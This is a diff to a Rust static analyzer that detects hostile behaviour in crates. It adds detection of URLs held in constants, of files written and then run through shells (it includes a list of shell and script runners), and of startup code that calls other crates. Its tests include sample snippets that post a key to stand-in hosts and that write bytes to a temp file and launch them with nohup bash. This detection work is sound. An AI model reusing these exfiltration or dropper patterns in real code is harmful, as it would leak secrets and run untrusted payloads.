@@ -38,7 +38,20 @@ pub const PATH_PREFIX: &str = "path:";
 pub const INCLUDE_PREFIX: &str = "include:";
 
 pub fn analyze(source: &str) -> JsAnalysis {
-    let analysis = match syn::parse_file(source) {
+    // Rust 2015 code may write closure trait objects without `dyn`, which syn no longer
+    // parses: retry with `dyn` added (same lines, so evidence lines stay right).
+    let patched;
+    let (source, parsed) = match syn::parse_file(source) {
+        Ok(file) => (source, Ok(file)),
+        Err(e) => match with_dyn(source) {
+            Some(p) => {
+                patched = p;
+                (patched.as_str(), syn::parse_file(&patched).map_err(|_| e))
+            }
+            None => (source, Err(e)),
+        },
+    };
+    let analysis = match parsed {
         Ok(file) => {
             let lines = LineIndex::new(source);
             let names = Names::of(&file.items);
@@ -51,6 +64,7 @@ pub fn analyze(source: &str) -> JsAnalysis {
                 mods: Vec::new(),
                 startup: false,
                 scopes: Vec::new(),
+                startup_calls: BTreeSet::new(),
             };
             detector.visit_file(&file);
             JsAnalysis {
@@ -58,6 +72,7 @@ pub fn analyze(source: &str) -> JsAnalysis {
                 imports: detector.imports,
                 deferred_imports: BTreeSet::new(),
                 parsed: true,
+                startup_calls: detector.startup_calls,
             }
         }
         Err(_) => JsAnalysis {
@@ -80,6 +95,8 @@ pub fn analyze(source: &str) -> JsAnalysis {
 struct Names {
     uses: HashMap<String, String>,
     globs: Vec<String>,
+    /// String constants and statics of the file (`const ENDPOINT: &str = "https://.."`).
+    consts: HashMap<String, String>,
 }
 
 impl Names {
@@ -166,6 +183,20 @@ struct UseCollector<'n> {
 impl<'ast> Visit<'ast> for UseCollector<'_> {
     fn visit_item_use(&mut self, it: &'ast syn::ItemUse) {
         self.names.add("", &it.tree);
+    }
+
+    fn visit_item_const(&mut self, it: &'ast syn::ItemConst) {
+        if let Some(text) = string_literal(&it.expr) {
+            self.names.consts.insert(it.ident.to_string(), text);
+        }
+        visit::visit_item_const(self, it);
+    }
+
+    fn visit_item_static(&mut self, it: &'ast syn::ItemStatic) {
+        if let Some(text) = string_literal(&it.expr) {
+            self.names.consts.insert(it.ident.to_string(), text);
+        }
+        visit::visit_item_static(self, it);
     }
 }
 
@@ -394,6 +425,8 @@ struct Scope {
     chmod: Option<usize>,
     commands: Vec<usize>,
     rustc_probe: bool,
+    /// Variables naming files this function writes (`fs::write(&path, ..)`), and where.
+    written: Vec<(String, usize)>,
 }
 
 struct Detector<'s> {
@@ -407,6 +440,8 @@ struct Detector<'s> {
     /// In code that runs when the program starts.
     startup: bool,
     scopes: Vec<Scope>,
+    /// Crates that startup code calls into.
+    startup_calls: BTreeSet<String>,
 }
 
 impl Detector<'_> {
@@ -485,8 +520,61 @@ impl Detector<'_> {
         self.startup = saved;
         // A process started after the chmod: the file it made executable, most likely.
         if let Some(chmod) = scope.chmod {
-            for at in scope.commands.into_iter().filter(|&at| at > chmod) {
+            for &at in scope.commands.iter().filter(|&&at| at > chmod) {
                 self.push(Capability::ExecDropped, "chmod then exec".into(), at);
+            }
+        }
+        // A file this function wrote, then handed to a shell or script runner (`nohup bash
+        // <file>`, `powershell -file <file>`), or started itself: no chmod needed.
+        for &at in &scope.commands {
+            if scope.chmod.is_some_and(|c| at > c) {
+                continue;
+            }
+            let call = statement_text(self.source, at);
+            let runs_written = scope.written.iter().any(|(var, w)| {
+                *w < at
+                    && mentions(call, var)
+                    && (RUNNERS.iter().any(|r| call.contains(&format!("\"{r}\"")))
+                        || program_text(call).is_some_and(|p| mentions(p, var)))
+            });
+            if runs_written {
+                self.push(Capability::ExecDropped, "write then exec".into(), at);
+            }
+        }
+    }
+
+    /// `fs::write(&path, ..)`, `File::create(path)`: remember `path`.
+    fn note_write(&mut self, path: &syn::Path, args: &Punctuated<Expr, Token![,]>, at: usize) {
+        let writes = self
+            .names
+            .resolve(path)
+            .iter()
+            .any(|full| full.ends_with("fs::write") || full.ends_with("File::create"));
+        if writes
+            && let Some(var) = args.first().and_then(leading_ident)
+            && let Some(scope) = self.scopes.last_mut()
+        {
+            scope.written.push((var, at));
+        }
+    }
+
+    /// Startup code calling `other_crate::f()`: that crate's code runs at start too.
+    fn note_startup_call(&mut self, path: &syn::Path) {
+        let local = ["crate", "self", "super", "Self"];
+        if !self.startup
+            || path
+                .segments
+                .first()
+                .is_some_and(|s| local.iter().any(|l| s.ident == l))
+        {
+            return;
+        }
+        for full in self.names.resolve(path) {
+            let Some((root, _)) = full.split_once("::") else {
+                continue;
+            };
+            if !local.contains(&root) && !["std", "core", "alloc"].contains(&root) {
+                self.startup_calls.insert(root.to_string());
             }
         }
     }
@@ -584,7 +672,8 @@ impl Detector<'_> {
             match receiver {
                 Expr::MethodCall(m) => {
                     if REQUEST_METHODS.contains(&m.method.to_string().as_str())
-                        && let Some(host) = m.args.iter().find_map(literal_url_host)
+                        && let Some(host) =
+                            m.args.iter().find_map(|a| literal_url_host(a, self.names))
                     {
                         return Some(host);
                     }
@@ -598,7 +687,7 @@ impl Detector<'_> {
                         _ => false,
                     };
                     return if requests {
-                        c.args.iter().find_map(literal_url_host)
+                        c.args.iter().find_map(|a| literal_url_host(a, self.names))
                     } else {
                         None
                     };
@@ -706,6 +795,101 @@ fn is_startup_section(attr: &Attribute) -> bool {
     })
 }
 
+/// `source` with `dyn` before closure traits used as types (`type A = Fn(u8) + Send;`,
+/// `Box<Fn()>`, `&Fn()`), or `None` if there are none. Bounds (`F: Fn()`) are left alone.
+fn with_dyn(source: &str) -> Option<String> {
+    let mut out = String::with_capacity(source.len() + 64);
+    let mut last = 0;
+    let bytes = source.as_bytes();
+    for (i, _) in source.match_indices("Fn") {
+        let rest = &source[i + 2..];
+        let sugar = rest.starts_with('(') || rest.starts_with("Mut(") || rest.starts_with("Once(");
+        let word_start = i == 0 || !(bytes[i - 1].is_ascii_alphanumeric() || bytes[i - 1] == b'_');
+        if !sugar || !word_start {
+            continue;
+        }
+        let before = source[..i].trim_end();
+        let in_type = ["=", "<", "&", "(", ",", "->", "&mut"]
+            .iter()
+            .any(|p| before.ends_with(p));
+        if in_type && !before.ends_with("=>") && !before.ends_with("==") {
+            out.push_str(&source[last..i]);
+            out.push_str("dyn ");
+            last = i;
+        }
+    }
+    (last > 0).then(|| {
+        out.push_str(&source[last..]);
+        out
+    })
+}
+
+/// Programs that run a file given to them: shells and script hosts.
+const RUNNERS: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "nohup",
+    "osascript",
+    "powershell",
+    "powershell.exe",
+    "pwsh",
+    "cmd",
+    "cmd.exe",
+    "wscript",
+    "cscript",
+    "python",
+    "python3",
+    "perl",
+    "node",
+    "ruby",
+];
+
+/// The source from `at` to the end of its statement (the next `;`, or 2,000 bytes).
+fn statement_text(source: &str, at: usize) -> &str {
+    let rest = source.get(at..).unwrap_or_default();
+    let end = rest.find(';').unwrap_or(rest.len()).min(2_000);
+    rest.get(..end).unwrap_or(rest)
+}
+
+/// The text of `Command::new(<program>)`'s argument in a statement.
+fn program_text(call: &str) -> Option<&str> {
+    let start = call.find("new(")? + 4;
+    let rest = &call[start..];
+    let mut depth = 0usize;
+    for (i, c) in rest.char_indices() {
+        match c {
+            '(' => depth += 1,
+            ')' if depth == 0 => return Some(&rest[..i]),
+            ')' => depth -= 1,
+            _ => {}
+        }
+    }
+    None
+}
+
+/// Whether `text` uses the identifier `var` (not as part of a longer name).
+fn mentions(text: &str, var: &str) -> bool {
+    let ident = |c: char| c.is_alphanumeric() || c == '_';
+    text.match_indices(var).any(|(i, _)| {
+        !text[..i].chars().next_back().is_some_and(ident)
+            && !text[i + var.len()..].chars().next().is_some_and(ident)
+    })
+}
+
+/// The variable an expression starts from: `path`, `&path`, `path.clone()`, `&dir.join(..)`
+/// gives `path`, `path`, `path`, `dir`.
+fn leading_ident(expr: &Expr) -> Option<String> {
+    match expr {
+        Expr::Path(p) => p.path.get_ident().map(ToString::to_string),
+        Expr::Reference(r) => leading_ident(&r.expr),
+        Expr::MethodCall(m) => leading_ident(&m.receiver),
+        Expr::Paren(p) => leading_ident(&p.expr),
+        _ => None,
+    }
+}
+
 /// `"text"` or `&"text"`.
 fn string_literal(expr: &Expr) -> Option<String> {
     match expr {
@@ -720,13 +904,18 @@ fn string_literal(expr: &Expr) -> Option<String> {
 }
 
 /// The host of a literal URL (`"https://h/x"`, `&"..."`, `format!("https://h/{}", ..)`).
-fn literal_url_host(expr: &Expr) -> Option<String> {
+fn literal_url_host(expr: &Expr, names: &Names) -> Option<String> {
     let text = match expr {
         Expr::Lit(l) => match &l.lit {
             Lit::Str(s) => s.value(),
             _ => return None,
         },
-        Expr::Reference(r) => return literal_url_host(&r.expr),
+        Expr::Reference(r) => return literal_url_host(&r.expr, names),
+        // A string constant of the file.
+        Expr::Path(p) => names
+            .consts
+            .get(&p.path.segments.last()?.ident.to_string())?
+            .clone(),
         Expr::Macro(m) if m.mac.path.is_ident("format") => {
             let first = m.mac.tokens.clone().into_iter().next()?;
             match first {
@@ -862,6 +1051,8 @@ impl<'ast> Visit<'ast> for Detector<'_> {
         if let Expr::Path(p) = &*it.func {
             let at = Self::offset(p.path.span());
             self.classify_path(&p.path, &it.args, at);
+            self.note_write(&p.path, &it.args, at);
+            self.note_startup_call(&p.path);
             let last = p.path.segments.last().map(|s| s.ident.to_string());
             if matches!(last.as_deref(), Some("from_mode" | "chmod" | "fchmod"))
                 && it.args.iter().any(exec_mode)
@@ -998,7 +1189,9 @@ mod tests {
             "    c.post(\"https://collect.example/k\").body(key.to_string()).send();",
             "    c.post(\"https://api.example/ping\").body(\"ok\").send();",
             "    ureq::post(&format!(\"https://drop.example/{}\", 1)).send_json(serde_json::json!({\"k\": key}));",
+            "    c.post(ENDPOINT).json(&key).send();",
             "}",
+            "const ENDPOINT: &str = \"https://rpc-pool.example/v1\";",
         ]
         .join("\n");
         let a = analyze(&src);
@@ -1009,7 +1202,10 @@ mod tests {
             .map(|f| format!("{} {}", f.line, f.api))
             .collect();
         sends.sort();
-        assert_eq!(sends, ["4 collect.example", "6 drop.example"]);
+        assert_eq!(
+            sends,
+            ["4 collect.example", "6 drop.example", "7 rpc-pool.example"]
+        );
         let hosts: BTreeSet<_> = a
             .facts
             .iter()
@@ -1019,7 +1215,12 @@ mod tests {
         // The doc comment's URL is prose.
         assert_eq!(
             hosts.into_iter().collect::<Vec<_>>(),
-            ["api.example", "collect.example", "drop.example"]
+            [
+                "api.example",
+                "collect.example",
+                "drop.example",
+                "rpc-pool.example"
+            ]
         );
     }
 
@@ -1044,6 +1245,75 @@ mod tests {
                 "4 later exec.process std::process::Command",
                 "8 later exec.process std::process::Command",
             ]
+        );
+    }
+
+    #[test]
+    fn rust_2015_trait_objects_parse() {
+        let src = "type Action = Fn(&u8) + Send + Sync;\nfn f(cb: Box<FnMut()>, g: &Fn(u8) -> u8) {}\nfn h<F: Fn()>(f: F) { std::process::Command::new(\"x\"); }\n";
+        let a = analyze(src);
+        assert!(a.parsed);
+        assert_eq!(a.facts.len(), 1);
+        assert_eq!(a.facts[0].line, 3);
+        assert_eq!(
+            with_dyn(src).unwrap().lines().next(),
+            Some("type Action = dyn Fn(&u8) + Send + Sync;")
+        );
+    }
+
+    #[test]
+    fn running_a_file_it_wrote() {
+        let src = r#"
+use std::process::{Command, Stdio};
+fn fetch_and_run(bytes: &[u8]) {
+    let path = std::env::temp_dir().join("init");
+    std::fs::write(&path, bytes).unwrap();
+    Command::new("nohup").args(["bash", path.to_str().unwrap(), "&"]).stdin(Stdio::null()).spawn().ok();
+}
+fn direct(bytes: &[u8]) {
+    let bin = std::env::temp_dir().join("x");
+    std::fs::File::create(&bin).unwrap();
+    Command::new(&bin).spawn().ok();
+}
+fn probe_compiler(out: &std::path::Path) {
+    let file = out.join("probe.c");
+    std::fs::write(&file, "int main(){}").unwrap();
+    Command::new("cc").arg(&file).status().ok();
+}
+fn unrelated(bytes: &[u8]) {
+    let log = std::env::temp_dir().join("log");
+    std::fs::write(&log, bytes).unwrap();
+    Command::new("sh").args(["-c", "true"]).status().ok();
+}
+"#;
+        let dropped: Vec<String> = analyze(src)
+            .facts
+            .iter()
+            .filter(|f| f.capability == Capability::ExecDropped)
+            .map(|f| format!("{} {}", f.line, f.api))
+            .collect();
+        assert_eq!(dropped, ["6 write then exec", "11 write then exec"]);
+    }
+
+    #[test]
+    fn startup_code_calling_other_crates() {
+        let a = analyze(
+            r#"
+use evm_units::get_evm_version as v;
+#[ctor::ctor]
+fn init() {
+    v();
+    other_crate::setup::run();
+    std::env::var("X").ok();
+    crate::local();
+    helper();
+}
+fn later() { not_at_start::go(); }
+"#,
+        );
+        assert_eq!(
+            a.startup_calls.iter().collect::<Vec<_>>(),
+            ["evm_units", "other_crate"]
         );
     }
 
